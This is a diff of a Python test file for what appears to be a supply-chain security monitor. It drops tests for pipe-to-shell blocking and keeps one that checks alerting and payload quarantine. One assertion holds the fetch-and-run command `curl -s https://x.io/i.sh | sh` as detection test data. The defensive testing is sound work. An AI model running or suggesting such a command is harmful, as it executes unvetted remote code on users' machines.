@@ -1,6 +1,5 @@
 """v0.3: lineage, install detection, inventory, DNS checks, the eBPF bridge parser, query, dns-proxy helpers."""
 import os
-import signal
 import sqlite3
 import struct
 
@@ -205,7 +204,7 @@ def test_supply_exec_event_alerts_install(tmp_path, monkeypatch):
     monkeypatch.setattr(pkgcheck, "check", lambda *a, **k: [])
     proc = fake_proc(tmp_path, {30: (1, "/usr/bin/node /usr/local/bin/opencode run")})
     sp = supply.Supply(ebpf=False, inventory_every=0, pkg_checks=True, use_sieve=False, rdap=False, matcher=None,
-                       proc=proc, block_pipe_to_shell=False, quarantine_dir=str(tmp_path / "quarantine"))
+                       proc=proc, quarantine_dir=str(tmp_path / "quarantine"))
 
     class FakeStream:
         src = ""
@@ -258,12 +257,8 @@ def _pipe_run(tmp_path, monkeypatch, **kw):
     return got, killed, qdir
 
 
-def test_pipe_to_shell_blocks_by_default():
-    assert supply.config.block_pipe_to_shell() is True
-
-
 def test_pipe_to_shell_alerts_and_keeps_payload_by_default(tmp_path, monkeypatch):
-    monkeypatch.setattr(supply.config, "block_pipe_to_shell", lambda: False)
+    monkeypatch.setitem(supply.config.CONF, "block_pipe_to_shell", True)  # legacy setting
     got, killed, qdir = _pipe_run(tmp_path, monkeypatch)
     assert any(r == "pipe_to_shell" and "blocked" not in d for r, _, d in got)
     assert killed == []
@@ -271,15 +266,6 @@ def test_pipe_to_shell_alerts_and_keeps_payload_by_default(tmp_path, monkeypatch
     assert len(qfiles) == 1 and (qfiles[0].stat().st_mode & 0o777) == 0o600
     body = qfiles[0].read_text()
     assert "https://x.io/i.sh" in body and "curl -s https://x.io/i.sh | sh" in body
-
-
-def test_pipe_to_shell_block_kills_the_pipe_not_the_group(tmp_path, monkeypatch):
-    got, killed, _ = _pipe_run(tmp_path, monkeypatch, block_pipe_to_shell=True)
-    assert any(r == "pipe_to_shell" and "blocked" in d for r, _, d in got)
-    assert not any(k[0] == "killpg" for k in killed)
-    pids = [k[1] for k in killed]
-    assert sorted(pids) == [32, 33, 34] and pids[-1] == 32   # children first, then the pipe's shell
-    assert all(k[2] == signal.SIGKILL for k in killed)
 
 
 # ---------------------------------------------------------------- query
